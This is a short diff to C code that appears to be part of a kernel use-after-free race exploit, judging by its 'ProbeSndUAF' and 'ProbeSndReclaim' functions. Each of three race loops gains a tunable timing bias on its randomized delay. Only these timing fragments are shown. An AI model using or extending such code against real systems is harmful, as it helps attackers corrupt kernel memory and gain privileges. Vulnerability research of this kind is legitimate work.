@@ -877,6 +877,7 @@ static void snd_single_shot(int kfd, uint32_t kunit, struct sockaddr_in *dst,
 static atomic_int g_closer_req;
 static atomic_int g_closer_done;
 static atomic_int g_closer_fd;
+int g_snd_bias_us = 0;
 static atomic_uint_fast64_t g_closer_delay_ns;
 static atomic_uint_fast64_t g_sig_ns;
 static atomic_int g_closer_errno;
@@ -1377,6 +1378,7 @@ void ProbeSndUAF(void) {
         int b = (int)(rounds % (uint64_t)nb);
         uint64_t jit = (uint64_t)(rand() % (int)(step_us * 1000));
         uint64_t delay_ns = (lo_us + (uint64_t)b * step_us) * 1000 + jit;
+        { int64_t d2 = (int64_t)delay_ns + (int64_t)g_snd_bias_us * 1000; if (d2 < 0) d2 = 0; delay_ns = (uint64_t)d2; }
         if (delay_ns > hi_us * 1000) delay_ns = hi_us * 1000;
         int bidx = (int)((delay_ns / 1000 - lo_us) / step_us);
         if (bidx < 0) bidx = 0;
@@ -1876,6 +1878,7 @@ void ProbeSndReclaim(void) {
         int b = (int)(rounds % (uint64_t)nb);
         uint64_t jit = (uint64_t)(rand() % (int)(step_us * 1000));
         uint64_t delay_ns = (lo_us + (uint64_t)b * step_us) * 1000 + jit;
+        { int64_t d2 = (int64_t)delay_ns + (int64_t)g_snd_bias_us * 1000; if (d2 < 0) d2 = 0; delay_ns = (uint64_t)d2; }
         if (delay_ns > hi_us * 1000) delay_ns = hi_us * 1000;
         int bidx = (int)((delay_ns / 1000 - lo_us) / step_us);
         if (bidx < 0) bidx = 0;
@@ -2472,6 +2475,7 @@ void ProbeSndReclaim6(void) {
         int b = (int)(rounds % (uint64_t)nb);
         uint64_t jit = (uint64_t)(rand() % (int)(step_us * 1000));
         uint64_t delay_ns = (lo_us + (uint64_t)b * step_us) * 1000 + jit;
+        { int64_t d2 = (int64_t)delay_ns + (int64_t)g_snd_bias_us * 1000; if (d2 < 0) d2 = 0; delay_ns = (uint64_t)d2; }
         if (delay_ns > hi_us * 1000) delay_ns = hi_us * 1000;
         int bidx = (int)((delay_ns / 1000 - lo_us) / step_us);
         if (bidx < 0) bidx = 0;
